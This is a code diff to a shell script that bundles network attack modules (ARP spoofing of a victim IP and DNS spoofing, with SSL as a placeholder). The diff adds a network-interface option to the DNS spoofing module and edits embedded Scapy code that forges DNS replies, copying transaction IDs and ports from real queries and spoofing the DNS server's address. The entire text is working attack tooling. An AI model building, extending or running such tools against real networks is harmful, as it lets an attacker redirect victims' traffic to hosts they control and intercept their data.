@@ -6,7 +6,7 @@ usage() {
     echo ""
     echo "Module specific usage:"
     echo "  $0 arp <victim ip> [--dryrun]"
-    echo "  $0 dns [--dryrun]" # Placeholder for now
+    echo "  $0 dns --domain <X> --spoof-ip <Y> --interface <iface> [--dryrun]"
     echo "  $0 ssl [--dryrun]" # Placeholder for now
     echo ""
     echo "General options:"
@@ -64,6 +64,11 @@ validateGeneralFlags() {
                 spoofIP="$2"
                 shift 2
                 ;;
+            
+            --interface)
+                interface="$2"
+                shift 2
+                ;;
 
             *)
                 echo "Error: Unknown option $1"
@@ -97,6 +102,11 @@ validateModuleArguments() {
             if [ -z "$spoofIP" ]; then 
                 echo "Error: dns requires --spoof-ip"; 
                 return 1; 
+            fi
+
+            if [ -z "$interface" ]; then
+                echo "Error: dns requires --interface";
+                return 1;
             fi
             ;;
 
@@ -191,6 +201,7 @@ main() {
     local value=""
     local targetDomain=""
     local spoofIP=""
+    local interface=""
     local dryRun=false
 
     # Check if help was requested
@@ -268,7 +279,7 @@ main() {
         echo "Executing DNS spoofing"
 
         checkDependency python3 || exit 1
-        dnsSpoof "$targetDomain" "$spoofIP"
+        dnsSpoof "$targetDomain" "$spoofIP" "$interface"
 
         ;;
 
@@ -307,14 +318,14 @@ def handle(packet):
     # copy the fields out of the real query
     txid    = packet[DNS].id
     srcport = packet[UDP].sport
-    vIP     = packet[IP].src
+    victimIP     = packet[IP].src
     vMAC    = packet[Ether].src
-    sIP     = packet[IP].dst
+    serverIP     = packet[IP].dst
 
     # build the forged reply
     forged = (
         Ether(src=get_if_hwaddr(interface), dst=vMAC) /   
-        IP(src=sIP, dst=vIP) /                            # to look like it came from the DNS server
+        IP(src=serverIP, dst=victimIP) /                            # to look like it came from the DNS server
         UDP(sport=53, dport=srcport) /                    
         DNS(
             id=txid,                
@@ -332,8 +343,9 @@ PYTHON
 dnsSpoof() {
     local targetDomain="$1"
     local spoofIP="$2"
-    echo "DNS spoofing $targetDomain -> $spoofIP"
-    dnsSpoofThroughScapy "$targetDomain" "$spoofIP" "eth0"
+    local interface="$3"
+    echo "DNS spoofing $targetDomain -> $spoofIP -> $interface"
+    dnsSpoofThroughScapy "$targetDomain" "$spoofIP" "$interface"
 }
 
 main "$@"
